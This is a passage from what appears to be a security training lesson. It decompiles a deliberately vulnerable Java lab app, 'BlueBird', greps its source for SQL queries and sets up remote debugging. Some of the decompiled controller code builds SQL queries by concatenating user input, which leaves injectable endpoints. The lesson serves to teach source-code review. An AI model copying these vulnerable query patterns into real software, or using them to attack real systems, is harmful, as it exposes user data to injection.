+INFO:  Decompiling class org/springframework/boot/loader/ExecutableArchiveLauncher
+&lt;SNIP&gt;
+INFO:  Decompiling class com/bmdyy/bluebird/model/Post
+INFO:  ... done
+INFO:  Decompiling class com/bmdyy/bluebird/model/User
+INFO:  ... done
+</code></pre></div><p>Once <code>Fernflower</code> is done, we can enter <code>out</code> and there should be a single <code>JAR</code> file containg a bunch of source <code>.java</code> files. We can use the following command to extract them all:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">jar -xf BlueBird-0.0.1-SNAPSHOT.jar 
+Picked up _JAVA_OPTIONS: -Dawt.useSystemAAFontSettings=on -Dswing.aatext=true
+</code></pre></div><p>At this point, we should have the source <code>.java</code> files inside the <code>BOOT-INF/classes</code> directory.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">tree
+.
+├── BlueBird-0.0.1-SNAPSHOT.jar
+├── BOOT-INF
+│&nbsp;&nbsp; ├── classes
+│&nbsp;&nbsp; │&nbsp;&nbsp; ├── application.properties
+│&nbsp;&nbsp; │&nbsp;&nbsp; ├── com
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp; └── bmdyy
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;     └── bluebird
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;         ├── BlueBirdApplication.java
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;         ├── controller
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;         │&nbsp;&nbsp; ├── AuthController.java
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;         │&nbsp;&nbsp; ├── IndexController.java
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;         │&nbsp;&nbsp; ├── PostController.java
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;         │&nbsp;&nbsp; ├── ProfileController.java
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;         │&nbsp;&nbsp; └── ServerInfoController.java
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;         ├── model
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;         │&nbsp;&nbsp; ├── Post.java
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;         │&nbsp;&nbsp; └── User.java
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;         └── security
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;             ├── jwt
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;             │&nbsp;&nbsp; ├── AuthEntryPointJwt.java
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;             │&nbsp;&nbsp; ├── AuthTokenFilter.java
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;             │&nbsp;&nbsp; └── JwtUtils.java
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;             ├── services
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;             │&nbsp;&nbsp; ├── UserDetailsImpl.java
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;             │&nbsp;&nbsp; └── UserDetailsServiceImpl.java
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;             └── WebSecurityConfig.java
+│&nbsp;&nbsp; │&nbsp;&nbsp; ├── static
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp; └── css
+│&nbsp;&nbsp; │&nbsp;&nbsp; │&nbsp;&nbsp;     └── styles.css
+│&nbsp;&nbsp; │&nbsp;&nbsp; └── templates
+│&nbsp;&nbsp; │&nbsp;&nbsp;     ├── edit-profile.html
+│&nbsp;&nbsp; │&nbsp;&nbsp;     ├── error.html
+│&nbsp;&nbsp; │&nbsp;&nbsp;     ├── find-user.html
+│&nbsp;&nbsp; │&nbsp;&nbsp;     ├── forgot.html
+│&nbsp;&nbsp; │&nbsp;&nbsp;     ├── home-logged-in.html
+│&nbsp;&nbsp; │&nbsp;&nbsp;     ├── home-logged-out.html
+│&nbsp;&nbsp; │&nbsp;&nbsp;     ├── login.html
+│&nbsp;&nbsp; │&nbsp;&nbsp;     ├── profile.html
+│&nbsp;&nbsp; │&nbsp;&nbsp;     ├── reset.html
+│&nbsp;&nbsp; │&nbsp;&nbsp;     ├── server-info.html
+│&nbsp;&nbsp; │&nbsp;&nbsp;     └── signup.html
+│&nbsp;&nbsp; ├── classpath.idx
+│&nbsp;&nbsp; ├── layers.idx
+│&nbsp;&nbsp; └── lib
+&lt;SNIP&gt;
+25 directories, 136 files
+</code></pre></div><h2 id="section-2-h2-3" class="anchored">JD-GUI</h2>
+<p>Another open-source tool we can use to decompile <code>JAR</code> files is <a href="https://github.com/java-decompiler/jd-gui" target="_blank" rel="noopener noreferrer">JD-GUI</a>. As the name suggests, this one has a graphic interface which we can use to view the decompiled files. It works well, however the last release was in 2019 and the project might even be discontinued.</p>
+<p>We can download the latest release <code>JAR</code> file from <a href="https://github.com/java-decompiler/jd-gui/releases" target="_blank" rel="noopener noreferrer">here</a> and run it like so:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">java -jar jd-gui-1.6.6.jar BlueBird-0.0.1-SNAPSHOT.jar 
+Picked up _JAVA_OPTIONS: -Dawt.useSystemAAFontSettings=on -Dswing.aatext=true
+</code></pre></div><p><img class="md-image" src="../../assets/media/0b/0b32d7c9cb905dc9.webp" alt="Code editor interface displaying a project structure on the left and Java code for a profile controller on the right. The code includes methods for handling profile edits with validation and SQL queries." width="1560" height="919" loading="lazy" decoding="async" data-full="../../assets/media/0b/0b32d7c9cb905dc9.webp" data-caption="Code editor interface displaying a project structure on the left and Java code for a profile controller on the right. The code includes methods for handling profile edits with validation and SQL queries."></p>
+<p>We can use the UI to view the <code>.java</code> source files and even search for strings, variables or methods. Alternatively, <a href="https://code.visualstudio.com/" target="_blank" rel="noopener noreferrer">Visual Studio Code</a> can be used to look through the source code. You can save the source files by hitting <code>File &gt; Save All Sources</code> and then unzipping the created <code>ZIP</code> archive.</p>
+</div></section>
+<section class="lesson" id="section-3" data-section="3"><div class="lesson-kicker">Bagian 03</div><h1>Searching for Strings<a class="anchor" href="#section-3" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-3-h2-1" class="anchored">RegEx</h2>
+<p>Now that we have the decompiled source files for <code>BlueBird</code> we can start searching for vulnerabilities; in this case we are specifically interested in <code>SQL injection</code> vulnerabilities.</p>
+<p>In most cases, SQL queries are simply <code>strings</code> that are passed to a database to be processed. In the case where we want to identify <code>SQL injection</code> vulnerabilities, it is necessary to analyze the <code>SQL queries</code> being used in the program to see if any are vulnerable. Rather than manually scrolling through lines upon lines of code, we can use <code>Regular Expressions</code> (<code>RegEx</code>) to significantly speed up our efforts.</p>
+<p>In the table below are a few <code>RegEx</code> patterns that we can use.</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th>Query</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>SELECT|UPDATE|DELETE|INSERT|CREATE|ALTER|DROP</code></td>
+<td>Search for the basic SQL commands. Injection can occur in more than just SELECT statements, exploitation may just be a bit trickier.</td>
+</tr>
+<tr>
+<td><code>(WHERE|VALUES).*?'</code></td>
+<td>Search for strings which include <code>WHERE</code> or <code>VALUES</code> and then a <code>single quote</code>, which could indicate a string concatenation.</td>
+</tr>
+<tr>
+<td><code>(WHERE|VALUES).*" \+</code></td>
+<td>Search for strings which include <code>WHERE</code> or <code>VALUES</code> followed by a double quote and a plus sign, which could indicate a string concatenation.</td>
+</tr>
+<tr>
+<td><code>.*sql.*"</code></td>
+<td>Search for lines which include <code>sql</code> and then a <code>double quote</code>.</td>
+</tr>
+<tr>
+<td><code>jdbcTemplate</code></td>
+<td>Search for lines which include <code>jdbcTemplate</code>. There are various ways to interact with <code>SQL</code> databases in <code>Java</code>. <code>JdbcTemplate</code> is one of them; others include <code>JPA</code> and <code>Hibernate</code>.</td>
+</tr>
+</tbody>
+</table></div><p>When analyzing source code, it is useful to take note of the <code>libraries used</code> as well as the <code>coding style</code> so you can adapt your search queries to be more effective. For example, as we look through the results in <code>BlueBird</code>, we will notice that the developer always stores <code>SQL</code> queries in a variable named <code>sql</code>, so that's something we could look for specifically.</p>
+<h2 id="section-3-h2-2" class="anchored">Grep</h2>
+<p>One way we can use these <code>RegEx</code> patterns against the decompiled source files is with <a href="https://man7.org/linux/man-pages/man1/grep.1.html" target="_blank" rel="noopener noreferrer">grep</a>, which is a <code>command-line</code> tool used to search for <code>patterns</code> in <code>files</code>.</p>
+<p>The syntax to use <code>RegEx</code> with <code>grep</code> is <code>grep -E &lt;RegEx&gt; &lt;File&gt;</code>, but we can set a few more  arguments to improve our results, such as <code>--include *.java</code> to only search for matches in <code>.java</code> files, using <code>-n</code> to display line numbers, <code>-i</code> to ignore case, and <code>-r</code> to search recursively through a directory.</p>
+<p>As a result, the command we want to use will look something like this:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">grep -irnE 'SELECT|UPDATE|DELETE|INSERT|CREATE|ALTER|DROP' .
+./com/bmdyy/bluebird/controller/PostController.java:21:    public void createPost(@RequestParam String text, HttpServletResponse response) throws IOException {
+./com/bmdyy/bluebird/controller/PostController.java:25:            String sql = "INSERT INTO posts (text, author_id, posted_at) VALUES (?, ?, CURRENT_TIMESTAMP);";
+./com/bmdyy/bluebird/controller/PostController.java:26:            jdbcTemplate.update(sql, text, userDetails.getId());
+./com/bmdyy/bluebird/controller/AuthController.java:78:        String sql = "SELECT * FROM users WHERE id = ?";
+&lt;SNIP&gt;
+./com/bmdyy/bluebird/controller/ProfileController.java:109:        response.sendRedirect("/profile/edit?e=Details+updated!");
+./com/bmdyy/bluebird/security/services/UserDetailsServiceImpl.java:21:            String sql = "SELECT * FROM users WHERE username = ?";
+</code></pre></div><h2 id="section-3-h2-3" class="anchored">Visual Studio Code</h2>
+<p>Another more visual way to use these <code>RegEx</code> patterns is <a href="https://code.visualstudio.com/" target="_blank" rel="noopener noreferrer">Visual Studio Code</a>. We can use the <code>Search</code> feature by clicking on the <code>magnifying glass</code> on the left-hand side, entering the <code>RegEx</code> pattern, and then clicking the right-most button to enable <code>RegEx</code> search.</p>
+<p><img class="md-image" src="../../assets/media/06/06340dc23f4e0446.webp" alt="Visual Studio Code interface with a search for SQL queries across multiple Java files. The welcome page offers options to start a new file, open a folder, and view recent projects. Walkthroughs for getting started and boosting productivity are available." width="1351" height="795" loading="lazy" decoding="async" data-full="../../assets/media/06/06340dc23f4e0446.webp" data-caption="Visual Studio Code interface with a search for SQL queries across multiple Java files. The welcome page offers options to start a new file, open a folder, and view recent projects. Walkthroughs for getting started and boosting productivity are available."></p>
+<h2 id="section-3-h2-4" class="anchored">Results</h2>
+<p>Using either one of these methods, we can quickly identify the functions that use SQL queries. We can then go through them to try and identify ones that lack input sanitization.</p>
+<h4>Identifying the SQL Injection in /find-user</h4>
+<p>Using <code>grep</code> we can identify the following string concatenation in <code>IndexController.java</code>:</p>
+<p><img class="md-image" src="../../assets/media/41/415e6d553c4c1afd.webp" alt="Terminal output showing a search command for SQL queries with &quot;WHERE&quot; or &quot;VALUES&quot; in Java files. Result: IndexController.java:71 with a SQL query selecting users where the username matches a pattern." width="1075" height="179" loading="lazy" decoding="async" data-full="../../assets/media/41/415e6d553c4c1afd.webp" data-caption="Terminal output showing a search command for SQL queries with &quot;WHERE&quot; or &quot;VALUES&quot; in Java files. Result: IndexController.java:71 with a SQL query selecting users where the username matches a pattern."></p>
+<p>Taking a closer look at the code, we can see the function <code>findUser</code> which is mapped to <code>GET</code> requests to <code>/find-user</code>. This function takes a request parameter <code>u</code>. If this parameter matches the <code>RegEx</code> pattern contained in the variable <code>p</code> or contains a <code>space</code>, then the error message <code>"Illegal Search term"</code> is returned, otherwise <code>u</code> is used in a <code>SQL</code> query that populates the <code>users</code> list, which is then used as a <code>model attribute</code> when rendering <code>find-user</code>.</p>
+<p><img class="md-image" src="../../assets/media/43/43dc1facce6a7bc4.webp" alt="Visual Studio Code showing IndexController.java. The method findUser handles user search with SQL query SELECT * FROM users WHERE username LIKE ?. It includes input validation and error handling." width="1531" height="819" loading="lazy" decoding="async" data-full="../../assets/media/43/43dc1facce6a7bc4.webp" data-caption="Visual Studio Code showing IndexController.java. The method findUser handles user search with SQL query SELECT * FROM users WHERE username LIKE ?. It includes input validation and error handling."></p>
+<p>Looking at <code>resources/templates/find-user.html</code> we can see what happens with the <code>users</code> attribute; <a href="https://www.thymeleaf.org/" target="_blank" rel="noopener noreferrer">Thymeleaf</a> loops through the list and prints out the <code>Id</code>, <code>Name</code>, <code>Username</code> and <code>Description</code> values of the <code>user</code> object.</p>
+<p><img class="md-image" src="../../assets/media/63/634e5a51844a0449.webp" alt="HTML template for displaying user search results. Iterates over users, showing user ID, name, username, and description using Thymeleaf expressions." width="1176" height="791" loading="lazy" decoding="async" data-full="../../assets/media/63/634e5a51844a0449.webp" data-caption="HTML template for displaying user search results. Iterates over users, showing user ID, name, username, and description using Thymeleaf expressions."></p>
+<p>We will want to look into this later, as this is a clear SQL injection vulnerability.</p>
+<h4>Identifying the SQL Injection in /forgot</h4>
+<p>Using grep again, we come across the following line in <code>AuthController.java</code> where user-input is concatenated into a <code>SQL</code> query.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">grep -nrE '(WHERE|VALUES).*" +' .
+./controller/AuthController.java:134:               String sql = "SELECT * FROM users WHERE email = '" + email + "'";
+&lt;SNIP&gt;
+</code></pre></div><p>Opening up <code>AuthController.java</code>, we can see that this line happens in the <code>forgotPOST()</code> function which handles <code>POST</code> requests to <code>/forgot</code> and the <code>email</code> variable is user-input (<code>@RequestParam String email</code>) that is validated against a <code>RegEx</code> pattern before being used in the query.</p>
+<div class="code-block"><div class="code-head"><span>java</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-java"><span class="hljs-comment">// AuthController.java (Lines 121-164)</span>
+
+<span class="hljs-meta">@PostMapping({"/forgot"})</span>
+<span class="hljs-keyword">public</span> <span class="hljs-type">String</span> <span class="hljs-title function_">forgotPOST</span><span class="hljs-params">(<span class="hljs-meta">@RequestParam</span> String email, Model model, HttpServletRequest request, HttpServletResponse response)</span> <span class="hljs-keyword">throws</span> IOException {
+    <span class="hljs-keyword">if</span> (email.isEmpty()) {
+        response.sendRedirect(<span class="hljs-string">"/forgot?e=Please+fill+out+all+fields"</span>);
+        <span class="hljs-keyword">return</span> <span class="hljs-literal">null</span>;
+    } <span class="hljs-keyword">else</span> {
+        <span class="hljs-type">Pattern</span> <span class="hljs-variable">p</span> <span class="hljs-operator">=</span> Pattern.compile(<span class="hljs-string">"^.*@[A-Za-z]*\\.[A-Za-z]*$"</span>);
+        <span class="hljs-type">Matcher</span> <span class="hljs-variable">m</span> <span class="hljs-operator">=</span> p.matcher(email);
+        <span class="hljs-keyword">if</span> (!m.matches()) {
+        response.sendRedirect(<span class="hljs-string">"/forgot?e=Invalid+email!"</span>);
+        <span class="hljs-keyword">return</span> <span class="hljs-literal">null</span>;
+        } <span class="hljs-keyword">else</span> {
+        <span class="hljs-keyword">try</span> {
+            <span class="hljs-type">String</span> <span class="hljs-variable">sql</span> <span class="hljs-operator">=</span> <span class="hljs-string">"SELECT * FROM users WHERE email = '"</span> + email + <span class="hljs-string">"'"</span>;
+            <span class="hljs-type">User</span> <span class="hljs-variable">user</span> <span class="hljs-operator">=</span> (User)<span class="hljs-built_in">this</span>.jdbcTemplate.queryForObject(sql, <span class="hljs-keyword">new</span> <span class="hljs-title class_">BeanPropertyRowMapper</span>(User.class));
+            <span class="hljs-type">Long</span> <span class="hljs-variable">var10000</span> <span class="hljs-operator">=</span> user.getId();
+            <span class="hljs-type">String</span> <span class="hljs-variable">passwordResetHash</span> <span class="hljs-operator">=</span> DigestUtils.md5DigestAsHex((<span class="hljs-string">""</span> + var10000 + <span class="hljs-string">":"</span> + user.getEmail() + <span class="hljs-string">":"</span> + user.getPassword()).getBytes());
+            var10000 = user.getId();
+            <span class="hljs-type">String</span> <span class="hljs-variable">passwordResetLink</span> <span class="hljs-operator">=</span> <span class="hljs-string">"https://bluebird.htb/reset?uid="</span> + var10000 + <span class="hljs-string">"&amp;code="</span> + passwordResetHash;
+            logger.error(<span class="hljs-string">"TODO- Send email with link ["</span> + passwordResetLink + <span class="hljs-string">"]"</span>);
+            response.sendRedirect(<span class="hljs-string">"/forgot?e=Please+check+your+email+for+the+password+reset+link"</span>);
+            <span class="hljs-keyword">return</span> <span class="hljs-literal">null</span>;
+        } <span class="hljs-keyword">catch</span> (EmptyResultDataAccessException var11) {
+            response.sendRedirect(<span class="hljs-string">"/forgot?e=Email+does+not+exist"</span>);
+            <span class="hljs-keyword">return</span> <span class="hljs-literal">null</span>;
+        } <span class="hljs-keyword">catch</span> (Exception var12) {
+            <span class="hljs-type">String</span> <span class="hljs-variable">ipAddress</span> <span class="hljs-operator">=</span> request.getHeader(<span class="hljs-string">"X-FORWARDED-FOR"</span>);
+            <span class="hljs-keyword">if</span> (ipAddress == <span class="hljs-literal">null</span>) {
+                ipAddress = request.getRemoteAddr();
+            }
+
+            <span class="hljs-keyword">if</span> (ipAddress.equals(<span class="hljs-string">"127.0.1.1"</span>)) {
+                model.addAttribute(<span class="hljs-string">"errorMsg"</span>, var12.getMessage());
+                model.addAttribute(<span class="hljs-string">"errorStackTrace"</span>, Arrays.toString(var12.getStackTrace()));
+            } <span class="hljs-keyword">else</span> {
+                model.addAttribute(<span class="hljs-string">"errorMsg"</span>, <span class="hljs-string">"500 Internal Server Error"</span>);
+                model.addAttribute(<span class="hljs-string">"errorStackTrace"</span>, <span class="hljs-string">"Something happened on our side. Please try again later."</span>);
+            }
+
+            <span class="hljs-keyword">return</span> <span class="hljs-string">"error"</span>;
+        }
+        }
+    }
+}
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: If you don't know what <code>controllers</code> are, you can imagine them as API endpoints.</p>
+    </div>
+</div>
+<p>In the case of SQL errors, <code>Spring</code> writes error messages to <code>STDOUT</code>, but in this case we can see explicit exception handling was defined. In most cases we get a typical <code>500 Internal Server Error</code> response from the server, but if our client IP address matches <code>127.0.1.1</code> then it looks like a stacktrace is passed to the <code>Thymeleaf</code> template.</p>
+<p>This is something we will want to look into later, as SQL error output can be very useful.</p>
+<h4>Identifying the SQL injection in /profile</h4>
+<p>Using another one of the <code>RegEx</code> patterns with <code>grep</code>, we come across the following <code>SQL</code> query. In this case <code>user.getEmail()</code> is used in the query unsafely, but we have to take a closer look to see what the value this function returns is and more importantly whether we can manipulate it or not.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">grep -nrE '.*sql.*"' .
+&lt;SNIP&gt;
+./BOOT-INF/classes/com/bmdyy/bluebird/controller/ProfileController.java:40:      sql = "SELECT text, to_char(posted_at, 'dd.mm.yyyy, hh:mi') as posted_at_nice, username, name, author_id FROM posts JOIN users ON posts.author_id = users.id WHERE email = '" + user.getEmail() + "' ORDER BY posted_at DESC";
+&lt;SNIP&gt;
+</code></pre></div><p>Looking inside <code>ProfileController.java</code>, we find that this line is within the <code>profile()</code> function which is mapped to <code>GET</code> requests to <code>/profile/{id}</code>.</p>
+<div class="code-block"><div class="code-head"><span>java</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-java"><span class="hljs-comment">// ProfileController.java (Lines 28-47)</span>
+
+<span class="hljs-meta">@GetMapping({"/profile/{id}"})</span>
+<span class="hljs-keyword">public</span> <span class="hljs-type">String</span> <span class="hljs-title function_">profile</span><span class="hljs-params">(<span class="hljs-meta">@PathVariable</span> <span class="hljs-type">int</span> id, Model model, HttpServletResponse response)</span> <span class="hljs-keyword">throws</span> IOException {
+    String sql;
+    User user;
+    <span class="hljs-keyword">try</span> {
+        sql = <span class="hljs-string">"SELECT username, name, description, email, id FROM users WHERE id = ?"</span>;
+        user = (User)<span class="hljs-built_in">this</span>.jdbcTemplate.queryForObject(sql, <span class="hljs-keyword">new</span> <span class="hljs-title class_">Object</span>[]{id}, <span class="hljs-keyword">new</span> <span class="hljs-title class_">BeanPropertyRowMapper</span>(User.class));
+    } <span class="hljs-keyword">catch</span> (Exception var8) {
+        response.sendRedirect(<span class="hljs-string">"/"</span>);
+        <span class="hljs-keyword">return</span> <span class="hljs-literal">null</span>;
+    }
+
+    sql = <span class="hljs-string">"SELECT text, to_char(posted_at, 'dd.mm.yyyy, hh:mi') as posted_at_nice, username, name, author_id FROM posts JOIN users ON posts.author_id = users.id WHERE email = '"</span> + user.getEmail() + <span class="hljs-string">"' ORDER BY posted_at DESC"</span>;
+    <span class="hljs-type">List</span> <span class="hljs-variable">posts</span> <span class="hljs-operator">=</span> <span class="hljs-built_in">this</span>.jdbcTemplate.queryForList(sql);
+    model.addAttribute(<span class="hljs-string">"user"</span>, user);
+    model.addAttribute(<span class="hljs-string">"posts"</span>, posts);
+    <span class="hljs-type">UserDetailsImpl</span> <span class="hljs-variable">userDetails</span> <span class="hljs-operator">=</span> (UserDetailsImpl)SecurityContextHolder.getContext().getAuthentication().getPrincipal();
+    model.addAttribute(<span class="hljs-string">"userDetails"</span>, userDetails);
+    <span class="hljs-keyword">return</span> <span class="hljs-string">"profile"</span>;
+}
+</code></pre></div><p>A quick glance over this code tells us that the <code>User</code> object referenced in the vulnerable SQL query is initialized just above with the results from another query. This is good news for us if we can find a way to influence those results, so we'll take a closer look at this later.</p>
+</div></section>
+<section class="lesson" id="section-4" data-section="4"><div class="lesson-kicker">Bagian 04</div><h1>Live-Debugging Java Applications<a class="anchor" href="#section-4" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-4-h2-1" class="anchored">Introduction</h2>
+<p>Since we have the <code>JAR</code> file, we can use <a href="https://code.visualstudio.com/" target="_blank" rel="noopener noreferrer">Visual Studio Code</a> or <a href="https://www.eclipse.org/" target="_blank" rel="noopener noreferrer">Eclipse IDE</a> to remotely debug the application and see how our input is handled in real-time.</p>
+<h2 id="section-4-h2-2" class="anchored">Remote Debugging with Visual Studio Code</h2>
+<p>The first thing that we want to do, is install the <a href="https://marketplace.visualstudio.com/items?itemName=vscjava.vscode-java-pack" target="_blank" rel="noopener noreferrer">Extension Pack for Java</a> for <code>VSCode</code>.</p>
+<p>Once that's been installed, we're going to decompile <code>BlueBird</code> (if you haven't already) using <code>Fernflower</code>. As a reminder, this is what the commands look like:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">mkdir src
+java -jar fernflower.jar BlueBird-0.0.1-SNAPSHOT.jar src
+cd src
+jar -xf BlueBird-0.0.1-SNAPSHOT.jar
+</code></pre></div><p>At this point, we can launch <code>VSCode</code> and open the folder <code>src/BOOT-INF/classes</code>. We should have all the source files open, but a lot of lines will be underlined in red due to unresolved imports. We can fix this by navigating to <code>Java Projects &gt; Referenced Libraries</code> on the lefthand sidebar, clicking the <code>+</code> icon and selecting all the <code>JAR</code> files from the decompiled <code>src/BOOT-INF/lib</code> folder. After this is done, the errors should disappear.</p>
+<p><img class="md-image" src="../../assets/media/9a/9a844ebfb530fd8d.webp" alt="File explorer in Visual Studio Code showing a list of JAR files in the &quot;lib&quot; directory. Java project structure on the left with classes and referenced libraries." width="1568" height="954" loading="lazy" decoding="async" data-full="../../assets/media/9a/9a844ebfb530fd8d.webp" data-caption="File explorer in Visual Studio Code showing a list of JAR files in the &quot;lib&quot; directory. Java project structure on the left with classes and referenced libraries."></p>
+<p>Now, we want to hit <code>[CTRL]+[SHIFT]+[D]</code> to bring up the debug pane, and <code>create a launch.json file</code> with the following contents:</p>
+<div class="code-block"><div class="code-head"><span>json</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-json"><span class="hljs-punctuation">{</span>
+    <span class="hljs-attr">"version"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"0.2.0"</span><span class="hljs-punctuation">,</span>
+    <span class="hljs-attr">"configurations"</span><span class="hljs-punctuation">:</span> <span class="hljs-punctuation">[</span>
+        <span class="hljs-punctuation">{</span>
+            <span class="hljs-attr">"type"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"java"</span><span class="hljs-punctuation">,</span>
+            <span class="hljs-attr">"name"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"Remote Debugging"</span><span class="hljs-punctuation">,</span>
+            <span class="hljs-attr">"request"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"attach"</span><span class="hljs-punctuation">,</span>
+            <span class="hljs-attr">"hostName"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"127.0.0.1"</span><span class="hljs-punctuation">,</span>
+            <span class="hljs-attr">"port"</span><span class="hljs-punctuation">:</span> <span class="hljs-number">8000</span>
+        <span class="hljs-punctuation">}</span>
+    <span class="hljs-punctuation">]</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>Once all of this prepared, we will connect to the VM using SSH while forwarding port <code>8000</code>.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ssh -L 8000:127.0.0.1:8000 student@x.x.x.x
+</code></pre></div><p>Then, we can run the command below to launch <code>BlueBird</code> in remote debugging mode.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">student@bb01:~$ java -Xdebug -Xrunjdwp:transport=dt_socket,address=8000,server=y,suspend=y -jar /opt/bluebird/BlueBird-0.0.1-SNAPSHOT.jar
+
+Listening for transport dt_socket at address: 8000
+</code></pre></div><p>Finally, we can go back to <code>VSCode</code> and hit <code>[F5]</code> to start debugging. You can set a breakpoint by left-clicking to the left of a line number like this:</p>
+<p><img class="md-image" src="../../assets/media/63/6366f7ef8fa5fe4e.webp" alt="Visual Studio Code showing IndexController.java with a breakpoint set at line 37. The code includes methods for handling requests and user authentication. Project structure visible on the left." width="1126" height="786" loading="lazy" decoding="async" data-full="../../assets/media/63/6366f7ef8fa5fe4e.webp" data-caption="Visual Studio Code showing IndexController.java with a breakpoint set at line 37. The code includes methods for handling requests and user authentication. Project structure visible on the left."></p>
+<p>When lines with breakpoints are hit, execution will pause so that you can inspect variable values and control the program's flow by stepping through the lines of code.</p>
+<p><img class="md-image" src="../../assets/media/14/14eb90dddf7aa497.webp" alt="Visual Studio Code in debug mode showing IndexController.java. Variables panel displays local variables. Code includes SQL query and user authentication logic. Breakpoint at line 37, current line highlighted." width="1415" height="677" loading="lazy" decoding="async" data-full="../../assets/media/14/14eb90dddf7aa497.webp" data-caption="Visual Studio Code in debug mode showing IndexController.java. Variables panel displays local variables. Code includes SQL query and user authentication logic. Breakpoint at line 37, current line highlighted."></p>
+<h2 id="section-4-h2-3" class="anchored">Remote Debugging with Eclipse</h2>
+<p>Perhaps you're a fan of <code>Eclipse</code>. That's alright, the process is quite similar in this case. Go ahead and create a <code>new Java Project</code> with the following settings:</p>
+<p><img class="md-image" src="../../assets/media/70/7007bfff3cf3d000.webp" alt="New Java Project setup window. Project name: BlueBird. Default location selected. JRE: JavaSE-17. Project layout: separate folders for sources and class files. Options for working sets and module creation. Back, Next, Cancel, and Finish buttons." width="810" height="965" loading="lazy" decoding="async" data-full="../../assets/media/70/7007bfff3cf3d000.webp" data-caption="New Java Project setup window. Project name: BlueBird. Default location selected. JRE: JavaSE-17. Project layout: separate folders for sources and class files. Options for working sets and module creation. Back, Next, Cancel, and Finish buttons."></p>
+<p>We are going to import the "source" of <code>BlueBird</code> into the <code>Eclipse</code> project, so if you haven't already, decompile <code>BlueBird-0.0.1-SNAPSHOT.jar</code> using <code>Fernflower</code> as described in the <code>Decompiling Java Archives</code> section. Once that's ready, go ahead and copy the contents of the decompiled <code>classes/</code> folder into the <code>src/</code> folder for the <code>Eclipse</code> project we just made.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">cp -r src/BOOT-INF/classes/* ~/eclipse-workspace/BlueBird/src
+</code></pre></div><p>If you did that correctly, right-clicking in the <code>Package Explorer</code> and hitting <code>Refresh</code> should result in all the packages showing up (with red errors).</p>
